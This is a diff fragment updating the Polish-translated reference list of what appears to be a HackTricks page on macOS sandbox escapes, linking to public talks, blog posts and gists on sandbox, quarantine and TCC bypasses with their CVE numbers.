-- [3] [Jonathan Levin - Apple Sandbox: głębiej w odmętach (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
-- [4] [Mickey Jin - Nowa era ucieczek z macOS Sandbox](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (unquarantined drops via XPC services: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
-- [5] [The Eclectic Light Company - Objaśnienie: kwarantanna](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): TCC Bypass w macOS z użyciem Telegrama i DyLib Injection (część 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Ucieczka z Apple Sandbox przez uruchomienie pliku wykonywalnego](https://wts.dev/posts/sandbox-spawnattrs-escape/)
-- [8] [Siguza - sandbox-exec, ale dla wbudowanych profili](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
+- [1] [Jonathan Levin — Apple Sandbox: głębiej w odmęty (slajdy HITB GSEC 2016)](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha — ucieczka z piaskownicy Mac App Store](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin — Apple Sandbox: głębiej w odmęty (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin — nowa era ucieczek z piaskownicy macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (nieobjęte kwarantanną pliki dostarczane przez usługi XPC: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
+- [5] [The Eclectic Light Company – Objaśnienie: kwarantanna](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety – CVE-2023-26818 (Sandbox): obejście macOS TCC za pomocą Telegrama z użyciem wstrzykiwania DyLib (część 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [Ucieczka z piaskownicy Apple przez uruchomienie pliku wykonywalnego](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [8] [Siguza – sandbox-exec, ale dla wbudowanych profili](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
